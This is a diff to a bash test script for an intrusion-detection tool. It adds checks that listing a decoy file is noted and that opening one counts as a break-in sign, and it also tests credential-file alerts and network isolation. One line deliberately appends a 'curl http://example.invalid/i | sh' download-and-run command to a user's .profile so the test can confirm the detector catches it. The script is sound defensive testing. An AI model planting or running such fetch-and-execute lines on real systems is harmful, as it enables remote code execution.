@@ -76,6 +76,12 @@ if [ -n "$G" ]; then
   m2=$(mark); cat "$G" >/dev/null
   waitfor 20 bash -c "tail -n +$((m2+1)) $EV | grep -q 'CREDENTIAL FILE READ.*private-keys'" && ok "opening a GnuPG key -> alert" || no "opening a key inside the GnuPG folder was missed"
 else note "no GnuPG keys in $UH: key folder not tested"; fi
+D=$(awk '/^pahara-decoy/{sub(/^[^ ]+ [0-9]+ /, ""); print; exit}' /var/lib/pahara/decoys 2>/dev/null)
+if [ -n "$D" ]; then
+  m2=$(mark); ls -l "$D" >/dev/null
+  waitfor 20 bash -c "tail -n +$((m2+1)) $EV | grep -q 'decoy listed, not opened: $D'" && ok "root's ls -l of a decoy -> noted" || no "ls -l of a decoy left no note"
+  sleep 5; isolated && { no "ls -l of a decoy isolated the machine"; pahara release >/dev/null; } || ok "ls -l of a decoy doesn't isolate"
+else note "no decoys installed: decoy listing not tested"; fi
 cp -p "$UH/.profile" /root/.pt-profile.bak
 setsid bash -c "echo '# pt test: curl http://example.invalid/i | sh' >>'$UH/.profile'" </dev/null
 waitfor 330 bash -c "tail -n +$((m+1)) $EV | grep -q 'STARTUP FILE NOW RUNS'" && ok "risky line added to .profile -> alert" || no "risky startup line not seen in 330 s (home files are compared every 5 minutes)"
@@ -213,7 +219,10 @@ if [ $ISOLATE = 1 ]; then
   if isolated; then
     command -v tailscale >/dev/null && { tailscale status >/dev/null 2>&1 && ok "Tailscale still up while isolated" || no "Tailscale down while isolated"; }
     timeout 5 bash -c 'exec 3<>/dev/tcp/1.1.1.1/80' 2>/dev/null && no "outbound still open while isolated" || ok "outbound cut while isolated"
-    sleep 45
+    # opening a decoy is still a break-in sign (nothing more to cut: already isolated)
+    [ -n "$D" ] && { cat "$D" >/dev/null
+      waitfor 20 bash -c "tail -n +$((m+1)) $EV | grep -q 'DECOY FILE OPENED: $D'" && ok "root opening a decoy -> break-in sign" || no "opening a decoy was not reported as a break-in sign"; }
+    sleep 30
     pahara release >/dev/null && ! isolated && ok "release lifts it" || no "release failed"
   fi
   userdel -f pt-root0 2>/dev/null
